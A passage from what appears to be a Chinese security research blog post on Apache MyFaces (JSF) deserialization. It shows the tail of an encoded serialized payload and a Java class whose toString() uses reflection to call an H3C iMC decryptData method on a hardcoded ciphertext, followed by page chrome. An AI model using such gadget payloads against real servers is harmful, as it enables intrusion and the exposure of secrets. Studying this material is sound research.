class="hljs-number">2</span>b4sy0rUOuOdM5ccd2J6LPx8c6%<span class="hljs-number">2</span>b53QkrXjpFKgVnp07bad4n6CCBW8l98QIKwByAhLYdU2VpB/voaa2oU%<span class="hljs-number">2</span>burahQDFE8mIaFvmwyKOHiwyovIHCVymqKwNdWXm3iHLhYEQXL4k3z7MWm%<span class="hljs-number">2</span>bwbV2Dc9TXV4rs8E6M7ZvVM3B0pORK8vAhd2iLBkgFhGHw9ZgOwifGnyMzfxlUgG4chEOg57teuLurMPrulbEVBAEl7rRwobqvxb91sG%<span class="hljs-number">2</span>bGMrGWFL5%<span class="hljs-number">2</span>bwFvE56x7UEzHtE/o0IRtzTKi/EFnamrPT1046e7L8jABKDB/LjCX2qAOmqQkIz4gXrEFnHHYZ9LZc7t9ZZPNTJZjummuZuror/zwPbnsApwXlYsn2hDAZ7QlOBunA3t7omeOTI5keWXvmOH8eoEEN//SlmQblwhBZ7kSHPvStq0ZciiPptEzVjQ/k/gU2QbCSc7yG0MFbhcJEDQj4yKyJ/yTnOOmaKuNzZl%<span class="hljs-number">2</span>bPpEua%<span class="hljs-number">2</span>b28h2YCKipVb5S/wOCrg%<span class="hljs-number">2</span>bKD3DUFCbdWHQRqDaZyvYsc8C0X7fzutiVUlSB7OdGoCjub9WuW0d2eeDWZmOt3Wunms3SwAbE7R%<span class="hljs-number">2</span>bonCRVS8tiYWF8qiQS%<span class="hljs-number">2</span>bl0k8Gw/Hz6Njpfe0upLIAtPFNDuSf69qGg4isEmY2FtoSQTdD8vU0BdJatHrBArPgo9Qsp0jSJBlUz2OqteQg05PYO6gEBXVj/RiTBHI1/pOzlcE0wVZcLUHnxGNvckSCTiTnWbkWGJ8AYCvrM0PHZ/BYcKKRf3rMHoIqcAN%<span class="hljs-number">2</span>bORMhXcmAXRcvq29c5xqoOuvrMSJPDZmbZhcm/<span class="hljs-number">99</span>crGJSO5HxXQder9WKm2tVBaDLEC9ulpWyICJYgfxayoWkt6vwPcq2Tn20vn5RDpfqJKLNLbrV8g7JDRUUyW%<span class="hljs-number">2</span>bR6PRNunKhfJHvHcXAZ73mkCUf7cMUbNhqCbLSGP/D%<span class="hljs-number">2</span>bqpqWXk5ZWjsT4tQ9tFH9uvPIaNB7FlcFXI2I2A9oPoY0ltif%<span class="hljs-number">2</span>bb8BdPXVfpuZq8boHE4hY%<span class="hljs-number">2</span>b33BIl%<span class="hljs-number">2</span>bIa%<span class="hljs-number">2</span>bov6nyMmGIzCKYeRbfDJtk/<span class="hljs-number">45</span>EXvink6BIgA/<span class="hljs-number">205</span>la6vvqKTGQ32o1AtepBgKei604cVvbEP7UKor09Gz61mryE4D%<span class="hljs-number">2</span>biXG1prZGCT3LEtdASuCkmf4RTEc5wks2In3ElZSZl8zf3RsHA0dgbvrpnXe2wLPI%<span class="hljs-number">2</span>bUCAGO%<span class="hljs-number">2</span>biOG9/%<span class="hljs-number">2</span>bbCQJQNFmykkyRbmslfcilUxZ%<span class="hljs-number">2</span>bIg%<span class="hljs-number">2</span>bQuOs9FlMod2ICrkktOFFeZWNeznx737S8H4Nf2%<span class="hljs-number">2</span>bp2QNHY2I6GFGtWpqjeZ%<span class="hljs-number">2</span>bGmb1euM5Tzi06eJkoPrjkDT9VPoxCgpRMQl06x7NShkos7BCI9fV1%<span class="hljs-number">2</span>b17t5gWZvqAYzeQUsZLaiBXaZfuUtPuBmbq1re/dB/VgSOn4QX%<span class="hljs-number">2</span>b8AwwDjtfazsHw4aIdh4e2a1y/Ou2ZiI//EzkwIBksY6CluuPgocdvtOfNiWcXsfYs3UKLmL/<span class="hljs-number">48</span>A4Ls0OF1TrQK4UnfCYt1DGrwzfXnM9vLHznFaJenqvLY3yTiKN5SSVxvGwvhmp6PFW4Jj7G8NXdr/zN7HyC9Eg1Y1jKP7uiO%<span class="hljs-number">2</span>bGM2U/etvMOCKwnfP2MnbznP378fZHf1H9yiVVrn%<span class="hljs-number">2</span>bm%<span class="hljs-number">2</span>b0u8PV2MsOTgS6B7C8ItflgSfJz5dkJ8IssRAcY%<span class="hljs-number">2</span>bu/<span class="hljs-number">2</span>QjrW95BBMSRPu2EaCUm1IpuszXEwHYgDizWPzDB0hSRgCEjncpGhPX3i10bK4/snBaBcAxAa1e2er2LDe/<span class="hljs-number">4</span>WgaIwc9w2wKn3wXY5B87BKF5/Xq30NNf6EMRrQ9154rEkCJb4IU4sFsTuyYlfZatlV%<span class="hljs-number">2</span>bC2HM7u7FEbdVvr6yYK4oQqvfPmF5yRplwAYUQAvr1jwLbGYxhGaTy14UUrtvoyph5Sqebk2YTKjKX4U7xX5ha4YbyoVIMSRzdvB6YXDY3BId%<span class="hljs-number">2</span>bgmMWZtTf2UE%<span class="hljs-number">2</span>b9UAx/<span class="hljs-number">7</span>g30pQNXAFP1adq6ySd4x3dGVCe4YJcYe2gKWYVcWj5XPwUSt2fxdshzgFnjjqmRgxowH2u2nZU0xG539lnxIOlB</span><br></code></pre></td></tr></table></figure>
+
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">import</span> java.lang.reflect.Method;<br><br><span class="hljs-keyword">public</span> <span class="hljs-keyword">class</span> <span class="hljs-title class_">CustomClassName</span> &#123;<br>    <span class="hljs-type">public</span> <span class="hljs-title function_">CustomClassName</span><span class="hljs-params">()</span> &#123;&#125;<br><br>    <span class="hljs-type">String</span> <span class="hljs-title function_">run</span><span class="hljs-params">()</span> &#123;<br>        <span class="hljs-type">String</span> <span class="hljs-variable">className</span> <span class="hljs-operator">=</span> <span class="hljs-string">&quot;com.h3c.imc.byod.common.FuncUtil&quot;</span>;<br>        <span class="hljs-type">String</span> <span class="hljs-variable">decryptMethodName</span> <span class="hljs-operator">=</span> <span class="hljs-string">&quot;decryptData&quot;</span>; <br>        <span class="hljs-type">String</span> <span class="hljs-variable">encryptedData</span> <span class="hljs-operator">=</span> <span class="hljs-string">&quot;qJkMTNQwle2SSSLUwURNjA==&quot;</span>;<br>        <span class="hljs-type">StringBuilder</span> <span class="hljs-variable">result</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">StringBuilder</span>();<br>        result.append(<span class="hljs-string">&quot;Reflection Decryption Test\n\n&quot;</span>);<br>        result.append(<span class="hljs-string">&quot;Target Class    : &quot;</span>).append(className).append(<span class="hljs-string">&quot;\n&quot;</span>);<br>        result.append(<span class="hljs-string">&quot;Target Method   : &quot;</span>).append(decryptMethodName).append(<span class="hljs-string">&quot;\n&quot;</span>);<br>        result.append(<span class="hljs-string">&quot;Encrypted Data  : &quot;</span>).append(encryptedData).append(<span class="hljs-string">&quot;\n\n&quot;</span>);<br>        result.append(<span class="hljs-string">&quot;--------------------------------------------------\n&quot;</span>);<br><br>        <span class="hljs-keyword">try</span> &#123;<br>            <span class="hljs-type">ClassLoader</span> <span class="hljs-variable">classLoader</span> <span class="hljs-operator">=</span> Thread.currentThread().getContextClassLoader();<br>            <span class="hljs-type">Class</span>&lt;?&gt; <span class="hljs-variable">funcUtilClass</span> <span class="hljs-operator">=</span> classLoader.loadClass(className);<br><br>            <span class="hljs-comment">// 2. 获取目标解密方法</span><br>            <span class="hljs-type">Method</span> <span class="hljs-variable">decryptMethod</span> <span class="hljs-operator">=</span> funcUtilClass.getMethod(decryptMethodName, String.class);<br>            <br>            <span class="hljs-comment">// 3. 调用解密方法</span><br>            <span class="hljs-comment">// 同样，假设是静态方法，所以第一个参数是 null</span><br>            <span class="hljs-type">Object</span> <span class="hljs-variable">decryptedResult</span> <span class="hljs-operator">=</span> decryptMethod.invoke(<span class="hljs-literal">null</span>, encryptedData);<br><br>            result.append(<span class="hljs-string">&quot;Decryption Successful!\n\n&quot;</span>);<br>            result.append(<span class="hljs-string">&quot;Decrypted Result (Plaintext) : &quot;</span>).append(decryptedResult.toString()).append(<span class="hljs-string">&quot;\n&quot;</span>);<br><br>        &#125; <span class="hljs-keyword">catch</span> (Exception e) &#123;<br>            <span class="hljs-comment">// 如果出错，返回一个简洁的错误信息，因为你不需要详细的堆栈了</span><br>            result.append(<span class="hljs-string">&quot;[ERROR] Decryption failed.\n\n&quot;</span>);<br>            result.append(<span class="hljs-string">&quot;Error Type: &quot;</span>).append(e.getClass().getName()).append(<span class="hljs-string">&quot;\n&quot;</span>);<br>            <br>            <span class="hljs-comment">// 特别是 InvocationTargetException，它表示解密方法内部出错了</span><br>            <span class="hljs-comment">// (例如：密文格式错误、密钥不匹配等)</span><br>            <span class="hljs-keyword">if</span> (e <span class="hljs-keyword">instanceof</span> java.lang.reflect.InvocationTargetException) &#123;<br>                <span class="hljs-type">Throwable</span> <span class="hljs-variable">cause</span> <span class="hljs-operator">=</span> e.getCause();<br>                result.append(<span class="hljs-string">&quot;Cause: &quot;</span>).append(cause.toString());<br>            &#125; <span class="hljs-keyword">else</span> &#123;<br>                result.append(<span class="hljs-string">&quot;Message: &quot;</span>).append(e.getMessage());<br>            &#125;<br>        &#125;<br>        <br>        result.append(<span class="hljs-string">&quot;\n--------------------------------------------------&quot;</span>);<br>        <span class="hljs-keyword">return</span> result.toString();<br>    &#125;<br><br>    <span class="hljs-keyword">public</span> <span class="hljs-type">String</span> <span class="hljs-title function_">toString</span><span class="hljs-params">()</span> &#123;<br>        <span class="hljs-keyword">return</span> run();<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+                
+              </div>
+            
+            <hr/>
+            <div>
+              <div class="post-metas my-3">
+  
+  
+    <div class="post-meta">
+      <i class="iconfont icon-tags"></i>
+      
+        <a href="/tags/java-gadget/" class="print-no-link">#java-gadget</a>
+      
+    </div>
+  
+</div>
+
+
+              
+  
+
+  <div class="license-box my-3">
+    <div class="license-title">
+      <div>JSf框架(myfaces) 反序列化探索</div>
+      <div>https://unam4.github.io/2025/12/01/JSf框架-myfaces-反序列化探索/</div>
+    </div>
+    <div class="license-meta">
+      
+        <div class="license-meta-item">
+          <div>作者</div>
+          <div>unam4</div>
+        </div>
+      
+      
+        <div class="license-meta-item license-meta-date">
+          <div>发布于</div>
+          <div>2025年12月1日</div>
+        </div>
+      
+      
+      
+        <div class="license-meta-item">
+          <div>许可协议</div>
+          <div>
+            
+              
+              
+                <a class="print-no-link" target="_blank" href="https://creativecommons.org/licenses/by/4.0/">
+                  <span class="hint--top hint--rounded" aria-label="BY - 署名">
+                    <i class="iconfont icon-by"></i>
+                  </span>
+                </a>
+              
+            
+          </div>
+        </div>
+      
+    </div>
+    <div class="license-icon iconfont"></div>
+  </div>
+
+
+
+              
+                <div class="post-prevnext my-3">
+                  <article class="post-prev col-6">
+                    
+                    
+                      <a href="/2025/12/01/xxl-rpc-1-7-1/" title="xxl-rpc_1.7.1">
+                        <i class="iconfont icon-arrowleft"></i>
+                        <span class="hidden-mobile">xxl-rpc_1.7.1</span>
+                        <span class="visible-mobile">上一篇</span>
+                      </a>
+                    
+                  </article>
+                  <article class="post-next col-6">
+                    
+                    
+                      <a href="/2025/12/01/hertzbeat-1-6-1-rce/" title="hertzbeat -1.6.1 rce">
+                        <span class="hidden-mobile">hertzbeat -1.6.1 rce</span>
+                        <span class="visible-mobile">下一篇</span>
+                        <i class="iconfont icon-arrowright"></i>
+                      </a>
+                    
+                  </article>
+                </div>
+              
+            </div>
+
+            
+  
+  
+    <article id="comments" lazyload>
+      
+  <script type="text/javascript">
+    Fluid.utils.loadComments('#comments', function() {
+      var light = 'github-light';
+      var dark = 'github-dark';
+      var schema = document.documentElement.getAttribute('data-user-color-scheme');
+      if (schema === 'dark') {
+        schema = dark;
+      } else {
+        schema = light;
+      }
+      window.UtterancesThemeLight = light;
+      window.UtterancesThemeDark = dark;
+      var s = document.createElement('script');
+      s.setAttribute('src', 'https://utteranc.es/client.js');
+      s.setAttribute('repo', 'unam4/unam4-commect');
+      s.setAttribute('issue-term', 'pathname');
+      
+      s.setAttribute('label', 'utterances');
+      
+      s.setAttribute('theme', schema);
+      s.setAttribute('crossorigin', 'anonymous');
+      document.getElementById('comments').appendChild(s);
+    })
+  </script>
+  <noscript>Please enable JavaScript to view the comments</noscript>
+
+
+    </article>
+  
+
+
+          </article>
+        </div>
+      </div>
+    </div>
+
+    <div class="side-col d-none d-lg-block col-lg-2">
+      
+  <aside class="sidebar" style="margin-left: -1rem">
+    <div id="toc">
+  <p class="toc-header">
+    <i class="iconfont icon-list"></i>
+    <span>目录</span>
+  </p>
+  <div class="toc-body" id="toc-body"></div>
+</div>
+
+
+
+  </aside>
+
+
+    </div>
+  </div>
+</div>
+
+
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+
+
+
+
+    
+
+    
+      <a id="scroll-top-button" aria-label="TOP" href="#" role="button">
+        <i class="iconfont icon-arrowup" aria-hidden="true"></i>
+      </a>
+    
+
+    
+      <div class="modal fade" id="modalSearch" tabindex="-1" role="dialog" aria-labelledby="ModalLabel"
+     aria-hidden="true">
+  <div class="modal-dialog modal-dialog-scrollable modal-lg" role="document">
+    <div class="modal-content">
+      <div class="modal-header text-center">
+        <h4 class="modal-title w-100 font-weight-bold">搜索</h4>
+        <button type="button" id="local-search-close" class="close" data-dismiss="modal" aria-label="Close">
+          <span aria-hidden="true">&times;</span>
+        </button>
+      </div>
+      <div class="modal-body mx-3">
+        <div class="md-form mb-5">
+          <input type="text" id="local-search-input" class="form-control validate">
+          <label data-error="x" data-success="v" for="local-search-input">关键词</label>
+        </div>
+        <div class="list-group" id="local-search-result"></div>
+      </div>
+    </div>
+  </div>
+</div>
+
+    
+
+    
+  </main>
+
+  <footer>
+    <div class="footer-inner">
+  
+    <div class="footer-content">
+       <a href="https://hexo.io" target="_blank" rel="nofollow noopener"><span>Hexo</span></a> <i class="iconfont icon-love"></i> <a href="https://github.com/fluid-dev/hexo-theme-fluid" target="_blank" rel="nofollow noopener"><span>Fluid</span></a> 
+    </div>
+  
+  
+    <div class="statistics">
+  
+  
+
+  
+    
+      <span id="busuanzi_container_site_pv" style="display: none">
+        总访问量 
+        <span id="busuanzi_value_site_pv"></span>
+         次
+      </span>
+    
+    
+      <span id="busuanzi_container_site_uv" style="display: none">
+        总访客数 
+        <span id="busuanzi_value_site_uv"></span>
+         人
+      </span>
+    
+    
+  
+</div>
+
+  
+  
+  
+</div>
+
+  </footer>
+
+  <!-- Scripts -->
+  
+  <script  src="https://lib.baomitu.com/nprogress/0.2.0/nprogress.min.js" ></script>
+  <link  rel="stylesheet" href="https://lib.baomitu.com/nprogress/0.2.0/nprogress.min.css" />
+
+  <script>
+    NProgress.configure({"showSpinner":false,"trickleSpeed":100})
+    NProgress.start()
+    window.addEventListener('load', function() {
+      NProgress.done();
+    })
+  </script>
+
+
+<script  src="https://lib.baomitu.com/jquery/3.6.4/jquery.min.js" ></script>
+<script  src="https://lib.baomitu.com/twitter-bootstrap/4.6.1/js/bootstrap.min.js" ></script>
+<script  src="/js/events.js" ></script>
+<script  src="/js/plugins.js" ></script>
+
+
+  <script  src="https://lib.baomitu.com/typed.js/2.0.12/typed.min.js" ></script>
+  <script>
+    (function (window, document) {
+      var typing = Fluid.plugins.typing;
+      var subtitle = document.getElementById('subtitle');
+      if (!subtitle || !typing) {
+        return;
+      }
+      var text = subtitle.getAttribute('data-typed-text');
+      
+        typing(text);
+      
+    })(window, document);
+  </script>
+
+
+
+
+  
+    <script  src="/js/img-lazyload.js" ></script>
+  
+
+
+
+
+  
+<script>
+  Fluid.utils.createScript('https://lib.baomitu.com/tocbot/4.20.1/tocbot.min.js', function() {
+    var toc = jQuery('#toc');
+    if (toc.length === 0 || !window.tocbot) { return; }
+    var boardCtn = jQuery('#board-ctn');
+    var boardTop = boardCtn.offset().top;
+
+    window.tocbot.init(Object.assign({
+      tocSelector     : '#toc-body',
+      contentSelector : '.markdown-body',
+      linkClass       : 'tocbot-link',
+      activeLinkClass : 'tocbot-active-link',
+      listClass       : 'tocbot-list',
+      isCollapsedClass: 'tocbot-is-collapsed',
+      collapsibleClass: 'tocbot-is-collapsible',
+      scrollSmooth    : true,
+      includeTitleTags: true,
+      headingsOffset  : -boardTop,
+    }, CONFIG.toc));
+    if (toc.find('.toc-list-item').length > 0) {
+      toc.css('visibility', 'visible');
+    }
+
+    Fluid.events.registerRefreshCallback(function() {
+      if ('tocbot' in window) {
+        tocbot.refresh();
+        var toc = jQuery('#toc');
+        if (toc.length === 0 || !tocbot) {
+          return;
+        }
+        if (toc.find('.toc-list-item').length > 0) {
+          toc.css('visibility', 'visible');
+        }
+      }
+    });
+  });
+</script>
+
+
+  <script src=https://lib.baomitu.com/clipboard.js/2.0.11/clipboard.min.js></script>
+
+  <script>Fluid.plugins.codeWidget();</script>
+
+
+  
+<script>
+  Fluid.utils.createScript('https://lib.baomitu.com/anchor-js/4.3.1/anchor.min.js', function() {
+    window.anchors.options = {
+      placement: CONFIG.anchorjs.placement,
+      visible  : CONFIG.anchorjs.visible
+    };
+    if (CONFIG.anchorjs.icon) {
+      window.anchors.options.icon = CONFIG.anchorjs.icon;
+    }
+    var el = (CONFIG.anchorjs.element || 'h1,h2,h3,h4,h5,h6').split(',');
+    var res = [];
+    for (var item of el) {
+      res.push('.markdown-body > ' + item.trim());
+    }
+    if (CONFIG.anchorjs.placement === 'left') {
+      window.anchors.options.class = 'anchorjs-link-left';
+    }
+    window.anchors.add(res.join(', '));
+
+    Fluid.events.registerRefreshCallback(function() {
+      if ('anchors' in window) {
+        anchors.removeAll();
+        var el = (CONFIG.anchorjs.element || 'h1,h2,h3,h4,h5,h6').split(',');
+        var res = [];
+        for (var item of el) {
+          res.push('.markdown-body > ' + item.trim());
+        }
+        if (CONFIG.anchorjs.placement === 'left') {
+          anchors.options.class = 'anchorjs-link-left';
+        }
+        anchors.add(res.join(', '));
+      }
+    });
+  });
+</script>
+
+
+  
+<script>
+  Fluid.utils.createScript('https://lib.baomitu.com/fancybox/3.5.7/jquery.fancybox.min.js', function() {
+    Fluid.plugins.fancyBox();
+  });
+</script>
+
+
+  <script>Fluid.plugins.imageCaption();</script>
+
+  <script  src="/js/local-search.js" ></script>
+
+  <script defer src="https://busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js" ></script>
+
+
+
+
+
+<!-- 主题的启动项，将它保持在最底部 -->
+<!-- the boot of the theme, keep it at the bottom -->
+<script  src="/js/boot.js" ></script>
+
+
+  
+
+  <noscript>
+    <div class="noscript-warning">博客在允许 JavaScript 运行的环境下浏览效果更佳</div>
+  </noscript>
+</body>
+</html>
